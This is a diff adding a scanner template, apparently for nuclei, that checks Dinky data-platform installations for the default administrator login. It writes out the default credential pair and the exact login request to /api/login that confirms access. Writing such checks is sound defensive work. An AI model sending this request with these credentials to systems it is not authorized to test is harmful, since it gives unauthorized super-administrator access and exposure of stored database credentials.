@@ -1,0 +1,54 @@
+id: dinky-default-login
+name: Dinky - Default Login
+author: s4e-io
+severity: high
+description: Dinky ships with the default administrator credentials admin/dinky123!@#. An attacker can log in to the real-time data development platform as super administrator and create or submit Flink SQL jobs, manage data sources and read stored database credentials.
+tags:
+- dinky
+- datalinkdc
+- default-login
+- vuln
+- nuclei
+references:
+- https://github.com/DataLinkDC/dinky/blob/v1.2.5/docs/docs/get_started/quick_experience.md
+- https://github.com/DataLinkDC/dinky/blob/v1.2.5/script/sql/dinky-mysql.sql
+info:
+  cwe-id: CWE-522
+  cvss-score: 8.3
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+requests:
+- method: GET
+  path:
+  - /
+  redirects: true
+  max-redirects: 2
+- raw:
+  - 'POST /api/login HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/json
+
+
+    {"username":"{{username}}","password":"{{password}}","ldapLogin":false,"autoLogin":true}'
+  attack: pitchfork
+  payloads:
+    username:
+    - admin
+    password:
+    - dinky123!@#
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code == 200
+    - contains(content_type, "application/json")
+    - contains_all(body, "\"success\":true","\"code\":0","\"username\":\"admin\"")
+  - type: dsl
+    condition: and
+    dsl:
+    - ((status_code_1 == 200) && contains(body_1, "<title>Dinky</title>"))
